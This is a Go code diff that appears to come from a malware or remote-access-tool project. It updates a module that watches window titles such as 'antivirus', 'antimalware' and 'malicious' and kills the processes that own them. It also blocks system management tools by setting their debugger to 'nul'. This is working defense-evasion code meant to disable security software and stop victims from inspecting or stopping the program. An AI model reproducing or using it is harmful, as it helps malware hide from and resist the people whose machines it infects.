@@ -32,6 +32,7 @@ var TitleChangesToDetect = []string{
 	"rat",
 	"antivirus",
 	"antimalware",
+	"malicious",
 }
 
 var TitlesToDetect = []string{
@@ -86,7 +87,7 @@ var (
 		var pid uint32
 		windows.GetWindowThreadProcessId(windows.HWND(handle), &pid)
 
-		err = utils.TerminateProc(pid)
+		err = funcs.TerminateProc(pid)
 		if err != nil {
 			panicModeCallback()
 			return 0
@@ -129,7 +130,7 @@ var (
 			return 0
 		}
 
-		titles, err := utils.GetWindowTitlesFromPid(pid)
+		titles, err := utils.GetWindowTitlesFromPid(pid, true)
 		if err != nil {
 			return 0
 		}
@@ -137,8 +138,6 @@ var (
 		var detected bool
 
 		for _, title := range titles {
-			title = strings.ToLower(title)
-
 			if slices.Contains(TitlesToDetect, title) {
 				detected = true
 				break
@@ -157,13 +156,13 @@ var (
 
 func BlockManagementProcs() {
 	for _, proc := range ProcsToBlock {
-		funcs.BlockProcess(proc)
+		funcs.SetProcDebugger(proc, "nul")
 	}
 }
 
 func UnblockManagementProcs() {
 	for _, proc := range ProcsToBlock {
-		funcs.UnblockProcess(proc)
+		funcs.UnsetProcDebugger(proc)
 	}
 }
 
